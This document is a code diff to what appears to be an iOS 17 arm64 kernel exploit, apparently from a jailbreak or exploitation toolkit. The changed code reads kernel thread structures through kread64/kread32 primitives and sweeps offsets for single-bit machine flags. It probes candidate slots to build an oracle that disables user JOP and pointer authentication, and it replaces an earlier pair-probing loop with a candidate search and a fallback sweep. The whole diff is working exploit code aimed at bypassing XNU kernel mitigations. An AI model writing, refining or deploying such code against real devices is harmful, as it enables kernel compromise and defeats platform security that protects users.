@@ -890,13 +890,20 @@ static bool rc_try_restore_cached_machine_flags(uint64_t selfThreadAddr, uint64_
     if (!rc_validate_machine_flags_slot(selfThreadAddr, selfThreadAddr2, off, mask)) {
         return false;
     }
-    if (!pac_probe_ios17_slot_with_mask(off, mask)) {
-        return false;
+    if (pac_probe_disable_user_jop_slot(off, mask) ||
+        pac_probe_ios17_slot_with_mask(off, mask)) {
+        if (!pac_remote_oracle_ready()) {
+            off_thread_machine_flags = off;
+            g_RC_disableJopMask = mask;
+            g_RC_verifiedMachineFlagsOff = off;
+            g_RC_verifiedMachineFlagsMask = mask;
+        }
+        RC_BRIDGE_DIAG("ud-oracle=0x%x/%x", off, mask);
+        RC_DIAG("iOS17 arm64 oracle verified ud-cache off=0x%x bit=0x%x osv=%s",
+                off, mask, osv);
+        return true;
     }
-    RC_BRIDGE_DIAG("ud-oracle=0x%x/%x", off, mask);
-    RC_DIAG("iOS17 arm64 PAC oracle verified ud-cache off=0x%x bit=0x%x osv=%s",
-            off, mask, osv);
-    return true;
+    return false;
 }
 
 static void rc_commit_verified_machine_flags(void)
@@ -1213,11 +1220,86 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
         singleCands[j + 1] = key;
     }
 
-    int oracleTries = 0;
+    uint32_t tssOffs[64] = {0};
+    uint32_t tssMasks[64] = {0};
+    int tssCount = 0;
+    for (int i = 0; i < nCands && tssCount < 64; i++) {
+        if (__builtin_popcount(cands[i].mask) == 1) {
+            tssOffs[tssCount] = cands[i].off;
+            tssMasks[tssCount] = cands[i].mask;
+            tssCount++;
+        }
+    }
+
     char probeDiag[180];
     size_t pPos = 0;
     probeDiag[0] = '\0';
-    for (int i = 0; i < nCands && oracleTries < 48; i++) {
+
+    uint32_t verifiedOff = 0;
+    uint32_t verifiedMask = 0;
+    if (tssCount > 0 &&
+        pac_probe_disable_user_jop_candidates(tssOffs, tssMasks, tssCount, &verifiedOff, &verifiedMask)) {
+        off_thread_machine_flags = verifiedOff;
+        g_RC_disableJopMask = verifiedMask;
+        g_RC_verifiedMachineFlagsOff = verifiedOff;
+        g_RC_verifiedMachineFlagsMask = verifiedMask;
+        RC_BRIDGE_DIAG("tss=0x%x/%x(n=%d)", verifiedOff, verifiedMask, tssCount);
+        RC_DIAG("iOS17 arm64 XNU thread_set_state oracle active off=0x%x mask=0x%x (cand=%d)",
+                verifiedOff, verifiedMask, tssCount);
+        return true;
+    }
+    if (pac_last_probe_diag()[0] != '\0') {
+        int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos, " %s", pac_last_probe_diag());
+        if (m > 0) pPos += (size_t)m;
+    }
+
+    // Fallback sweep over every single-bit slot shared in selfThreadAddr & selfThreadAddr2
+    // across [0x40..0x3E0), in case all sampled target threads already shared that bit.
+    uint32_t tssAllOffs[256] = {0};
+    uint32_t tssAllMasks[256] = {0};
+    int tssAllCount = 0;
+    for (uint32_t off = 0x40U; off < 0x3E0U && tssAllCount < 256; off += 4U) {
+        if (rc_is_known_thread_slot(off)) continue;
+        uint64_t sq1 = kread64(selfThreadAddr + (off & ~7ULL));
+        uint64_t sq2 = kread64(selfThreadAddr2 + (off & ~7ULL));
+        if (is_kaddr_valid(sq1) || is_kaddr_valid(sq2)) continue;
+        uint32_t sw1 = kread32(selfThreadAddr + off);
+        uint32_t sw2 = kread32(selfThreadAddr2 + off);
+        uint32_t common = sw1 & sw2;
+        if (common == 0 || sw1 >= 0x10000U || sw2 >= 0x10000U) continue;
+        while (common != 0 && tssAllCount < 256) {
+            uint32_t bit = common & (~common + 1U);
+            common &= ~bit;
+            bool dup = false;
+            for (int k = 0; k < tssCount; k++) {
+                if (tssOffs[k] == off && tssMasks[k] == bit) { dup = true; break; }
+            }
+            if (!dup) {
+                tssAllOffs[tssAllCount] = off;
+                tssAllMasks[tssAllCount] = bit;
+                tssAllCount++;
+            }
+        }
+    }
+    if (tssAllCount > 0 &&
+        pac_probe_disable_user_jop_candidates(tssAllOffs, tssAllMasks, tssAllCount, &verifiedOff, &verifiedMask)) {
+        off_thread_machine_flags = verifiedOff;
+        g_RC_disableJopMask = verifiedMask;
+        g_RC_verifiedMachineFlagsOff = verifiedOff;
+        g_RC_verifiedMachineFlagsMask = verifiedMask;
+        RC_BRIDGE_DIAG("tss-all=0x%x/%x(n=%d)", verifiedOff, verifiedMask, tssAllCount);
+        RC_DIAG("iOS17 arm64 XNU thread_set_state sweep active off=0x%x mask=0x%x (cand=%d)",
+                verifiedOff, verifiedMask, tssAllCount);
+        return true;
+    }
+    if (pPos < 140 && pac_last_probe_diag()[0] != '\0') {
+        int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos,
+                         "%s%s", pPos ? "," : " ", pac_last_probe_diag());
+        if (m > 0) pPos += (size_t)m;
+    }
+
+    int oracleTries = 0;
+    for (int i = 0; i < nCands && oracleTries < 6; i++) {
         const RcFlagsCand *c = &cands[i];
         oracleTries++;
         if (pac_probe_ios17_slot_with_mask(c->off, c->mask)) {
@@ -1232,30 +1314,6 @@ static bool rc_prepare_ios17_pac_bridge(uint64_t selfThreadAddr, uint64_t selfTh
             int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos,
                              "%s%s", pPos ? "," : " ", pd);
             if (m > 0) pPos += (size_t)m;
-        }
-    }
-
-    int pairTries = 0;
-    int pairBound = nCands < 10 ? nCands : 10;
-    for (int i = 0; i < pairBound && pairTries < 24; i++) {
-        for (int j = i + 1; j < pairBound && pairTries < 24; j++) {
-            if (cands[i].off == cands[j].off) continue;
-            pairTries++;
-            if (pac_probe_ios17_slot_pair(cands[i].off, cands[i].mask,
-                                          cands[j].off, cands[j].mask)) {
-                RC_BRIDGE_DIAG("oracle=0x%x/%x+0x%x/%x",
-                               cands[i].off, cands[i].mask,
-                               cands[j].off, cands[j].mask);
-                RC_DIAG("iOS17 arm64 PAC oracle pair active 0x%x/%x + 0x%x/%x",
-                        cands[i].off, cands[i].mask,
-                        cands[j].off, cands[j].mask);
-                return true;
-            }
-            if (pairTries == 1 && pPos + 8 < sizeof(probeDiag) && pac_last_probe_diag()[0] != '\0') {
-                int m = snprintf(probeDiag + pPos, sizeof(probeDiag) - pPos,
-                                 "%s%s", pPos ? "," : " ", pac_last_probe_diag());
-                if (m > 0) pPos += (size_t)m;
-            }
         }
     }
 
